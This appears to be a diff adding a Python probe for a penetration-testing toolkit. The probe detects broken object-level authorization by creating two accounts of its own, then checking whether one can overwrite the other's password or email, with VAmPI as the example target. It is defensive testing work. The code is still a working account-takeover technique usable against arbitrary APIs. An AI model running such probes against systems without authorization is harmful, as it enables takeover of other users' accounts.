@@ -1,0 +1,344 @@
+#!/usr/bin/env python3
+"""Broken-Function/Object-Level-Authorization write probe (cross-user write).
+
+A classic API authorization flaw (OWASP API1/API5): an endpoint checks that the
+caller is *authenticated* but not that the object being written *belongs to them*,
+so user A can change user B's password, email or profile. VAmPI:
+``PUT /users/v1/{username}/password`` with A's token but B's username returns 204
+and B's password is now whatever A chose.
+
+Fully discovery-driven and app-agnostic, and SAFE: the probe creates TWO throwaway
+accounts that IT owns (A and B) via the discovered register endpoint, logs both in,
+then — authenticated as A — attempts to write to B's objects. Because both accounts
+belong to the probe, no third-party data is ever touched. A finding is emitted only
+on an *observed* cross-user effect:
+  * password takeover — after A writes B's password endpoint, logging in as B with
+    the attacker-chosen password succeeds; or
+  * profile/email overwrite — after A writes B's object, reading B's object back
+    (as B) shows the attacker-set sentinel value.
+
+Object URLs are derived from the discovered surface (the register collection prefix
++ B's own identifier, plus any templated per-user path from --urls). No app-specific
+route is hardcoded. Needs a register endpoint and a login endpoint (both passed by
+the orchestrator from recon); without them it is a no-op. Bounded, in-scope only,
+never raises.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import secrets
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-bfla-write-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_BEARER_KEYS = ("token", "access_token", "accessToken", "jwt", "auth_token",
+                "id_token", "session_token", "authToken")
+# sub-resources of a per-user object that commonly accept writes (conventions)
+_PW_SUBS = ("password", "passwd", "pass", "credentials", "reset-password")
+_EMAIL_SUBS = ("email", "mail", "profile", "contact")
+_PW_KEYS = ("password", "new_password", "newPassword", "pass", "passwd")
+_WRITE_METHODS = ("put", "post", "patch")
+_PLACEHOLDER = ("{", "}", ":id", "<id>", "%7b")  # templated path segment markers
+_INSECURE = False
+
+
+def _sess(auth: str = ""):
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*",
+                      "Content-Type": "application/json"})
+    if _INSECURE:
+        s.verify = False
+    if auth:
+        if auth.startswith("Authorization="):
+            s.headers["Authorization"] = auth.split("=", 1)[1]
+        else:
+            s.headers["Cookie"] = auth
+    return s
+
+
+def _json(resp):
+    try:
+        return resp.json()
+    except Exception:
+        return {}
+
+
+def _find_token(obj) -> str:
+    if isinstance(obj, dict):
+        for k in _BEARER_KEYS:
+            v = obj.get(k)
+            if isinstance(v, str) and len(v) >= 16:
+                return v
+        for v in obj.values():
+            t = _find_token(v)
+            if t:
+                return t
+    return ""
+
+
+def _cred():
+    u = secrets.token_hex(5)
+    uname = f"bf{u}"
+    return uname, f"{uname}@test.local", f"Pass!{secrets.token_hex(4)}"
+
+
+def _register_candidates(raw: str) -> list[str]:
+    """Expand the supplied register URL(s) into an ordered candidate list. Recon
+    sometimes harvests the collection root (e.g. /users/v1) rather than the actual
+    register route (/users/v1/register), so also derive conventional create
+    siblings. Generic — derived from the given path, not any app-specific route."""
+    out: list[str] = []
+    for u in raw.split(","):
+        u = u.strip().rstrip("/")
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        for cand in (u, f"{u}/register", f"{u}/signup", f"{u}/sign-up",
+                     f"{u}/users", f"{u}/create"):
+            if cand not in out:
+                out.append(cand)
+    return out
+
+
+def _register(reg_url, uname, email, pw, budget):
+    if budget[0] <= 0:
+        return False
+    budget[0] -= 1
+    try:
+        r = _sess().post(reg_url, json={"username": uname, "email": email,
+                                        "password": pw}, timeout=_TIMEOUT,
+                         allow_redirects=False)
+        return r.status_code in (200, 201)
+    except Exception:
+        return False
+
+
+def _login(login_url, identifier, pw, budget):
+    """Return an auth header/cookie string for (identifier, pw), or ''."""
+    if not login_url or budget[0] <= 0:
+        return ""
+    budget[0] -= 1
+    for body in ({"username": identifier, "password": pw},
+                 {"email": identifier, "password": pw},
+                 {"login": identifier, "password": pw}):
+        try:
+            r = requests.post(login_url, json=body, timeout=_TIMEOUT,
+                              verify=not _INSECURE, allow_redirects=False)
+        except Exception:
+            continue
+        if r.status_code not in (200, 201):
+            continue
+        tok = _find_token(_json(r))
+        if tok:
+            return f"Authorization=Bearer {tok}"
+        if r.cookies:
+            parts = [f"{c.name}={c.value}" for c in r.cookies if c.name]
+            if parts:
+                return "; ".join(parts)
+    return ""
+
+
+def _can_login(login_url, identifier, pw, budget) -> bool:
+    return bool(_login(login_url, identifier, pw, budget))
+
+
+def _collection_prefix(reg_url) -> tuple[str, str]:
+    """(scheme://netloc, collection path) from a register URL by dropping a trailing
+    register/signup-shaped segment. e.g. /users/v1/register -> /users/v1."""
+    p = urlparse(reg_url)
+    base = f"{p.scheme}://{p.netloc}"
+    segs = [s for s in p.path.split("/") if s]
+    if segs and segs[-1].lower() in ("register", "signup", "sign-up", "sign_up",
+                                      "create", "join", "enroll", "users", "user"):
+        segs = segs[:-1]
+    return base, "/" + "/".join(segs) if segs else ""
+
+
+def _object_bases(reg_url, extra_urls, ident) -> list[str]:
+    """Per-user object URLs for identifier `ident`: collection/{ident}, plus any
+    discovered templated per-user path with `ident` substituted into its placeholder
+    or numeric segment. Never targets a concrete foreign identifier."""
+    base, coll = _collection_prefix(reg_url)
+    out: list[str] = []
+    if coll:
+        out.append(f"{base}{coll}/{ident}")
+    for eu in extra_urls:
+        p = urlparse(eu)
+        if not p.path:
+            continue
+        low = p.path.lower()
+        segs = p.path.split("/")
+        changed = False
+        new = []
+        for s in segs:
+            sl = s.lower()
+            if (any(ph in sl for ph in _PLACEHOLDER) or (s.isdigit() and len(s) <= 6)):
+                new.append(ident)
+                changed = True
+            else:
+                new.append(s)
+        if changed:
+            u = f"{p.scheme}://{p.netloc}" + "/".join(new)
+            if u not in out:
+                out.append(u)
+    # dedupe, cap
+    seen, dedup = set(), []
+    for u in out:
+        if u not in seen:
+            seen.add(u)
+            dedup.append(u)
+    return dedup[:8]
+
+
+def _write(sess, method, url, body, budget):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    try:
+        r = sess.request(method.upper(), url, json=body, timeout=_TIMEOUT,
+                         allow_redirects=False)
+        time.sleep(0.1)
+        return r
+    except Exception:
+        return None
+
+
+def _try_password_takeover(a_sess, login_url, obj_base, b_id, b_email, budget):
+    """As A, write B's password endpoint; confirm by logging in as B with the new
+    value. Returns (url, method) on confirmed takeover, else None."""
+    newpw = f"Owned!{secrets.token_hex(4)}"
+    for sub in _PW_SUBS:
+        url = f"{obj_base}/{sub}"
+        for method in _WRITE_METHODS:
+            for pwkey in _PW_KEYS:
+                body = {pwkey: newpw, "username": b_id, "email": b_email}
+                r = _write(a_sess, method, url, body, budget)
+                if r is None or r.status_code not in (200, 201, 202, 204):
+                    continue
+                # confirm: can B now log in with the attacker-chosen password?
+                if _can_login(login_url, b_id, newpw, budget) or \
+                   _can_login(login_url, b_email, newpw, budget):
+                    return url, method.upper()
+            if budget[0] <= 0:
+                return None
+    return None
+
+
+def _try_profile_overwrite(a_sess, b_sess, obj_base, b_id, budget):
+    """As A, write a sentinel email to B's object; confirm by reading B's object
+    (as B) and seeing the sentinel. Returns (url, method) on confirmation."""
+    sentinel = f"owned-{secrets.token_hex(3)}@attacker.test"
+    for method in _WRITE_METHODS:
+        for body in ({"email": sentinel, "username": b_id},
+                     {"email": sentinel}):
+            r = _write(a_sess, method, obj_base, body, budget)
+            if r is None or r.status_code not in (200, 201, 202, 204):
+                continue
+            # confirm persistence by reading B's own object as B
+            if budget[0] <= 0:
+                return None
+            budget[0] -= 1
+            try:
+                rb = b_sess.get(obj_base, timeout=_TIMEOUT, allow_redirects=False)
+            except Exception:
+                rb = None
+            if rb is not None and rb.status_code == 200 and sentinel in rb.text:
+                return obj_base, method.upper()
+        if budget[0] <= 0:
+            return None
+    return None
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--register-url", default="")
+    ap.add_argument("--login-url", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+    findings, trace = [], []
+
+    if not args.register_url or not args.login_url:
+        print(json.dumps({"findings": [], "trace": [{"note": "no register/login url; skipped"}]}))
+        return 0
+
+    extra = [u.strip().split("?")[0] for u in args.urls.split(",")
+             if u.strip().lower().startswith(("http://", "https://"))
+             and (urlparse(u.strip()).hostname or "").lower() == host]
+    budget = [90]
+
+    # Provision two accounts the probe owns. Try each register candidate (the
+    # supplied URL + conventional create siblings) until one accepts both.
+    a_u, a_e, a_pw = _cred()
+    b_u, b_e, b_pw = _cred()
+    reg_url = ""
+    for cand in _register_candidates(args.register_url):
+        if budget[0] <= 0:
+            break
+        if _register(cand, a_u, a_e, a_pw, budget) and _register(cand, b_u, b_e, b_pw, budget):
+            reg_url = cand
+            break
+    if not reg_url:
+        print(json.dumps({"findings": [], "trace": [{"note": "could not self-register two accounts"}]}))
+        return 0
+    a_auth = _login(args.login_url, a_u, a_pw, budget) or _login(args.login_url, a_e, a_pw, budget)
+    b_auth = _login(args.login_url, b_u, b_pw, budget) or _login(args.login_url, b_e, b_pw, budget)
+    if not a_auth or not b_auth:
+        print(json.dumps({"findings": [], "trace": [{"note": "could not log in both accounts"}]}))
+        return 0
+    a_sess, b_sess = _sess(a_auth), _sess(b_auth)
+
+    for obj_base in _object_bases(reg_url, extra, b_u):
+        if budget[0] <= 0:
+            break
+        # (1) cross-user password takeover
+        hit = _try_password_takeover(a_sess, args.login_url, obj_base, b_u, b_e, budget)
+        if hit:
+            url, method = hit
+            trace.append({"url": url, "note": f"A changed B's password via {method}; B login confirmed"})
+            findings.append({
+                "type": "bfla_cross_user_write", "severity": "critical", "url": url,
+                "param": "password", "confirmed": True, "method": method,
+                "request_body": json.dumps({"password": "<attacker-chosen>", "username": b_u}),
+                "response": "write accepted (2xx); victim login with attacker password succeeded",
+                "evidence": (f"authenticated as user A, {method} {url} changed user B's "
+                             f"password; logging in as B with the attacker-chosen password "
+                             f"then succeeded -> account takeover via broken object-level "
+                             f"authorization (no ownership check on the write)"),
+            })
+            continue  # takeover is the strongest signal for this object
+        # (2) cross-user profile/email overwrite
+        hit = _try_profile_overwrite(a_sess, b_sess, obj_base, b_u, budget)
+        if hit:
+            url, method = hit
+            trace.append({"url": url, "note": f"A overwrote B's object via {method}; readback confirmed"})
+            findings.append({
+                "type": "bfla_cross_user_write", "severity": "high", "url": url,
+                "param": "email", "confirmed": True, "method": method,
+                "request_body": json.dumps({"email": "<attacker-sentinel>", "username": b_u}),
+                "response": "write accepted (2xx); victim object readback shows attacker value",
+                "evidence": (f"authenticated as user A, {method} {url} overwrote user B's "
+                             f"object; reading B's object back as B showed the attacker-set "
+                             f"value -> broken object-level authorization (no ownership check)"),
+            })
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 90 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
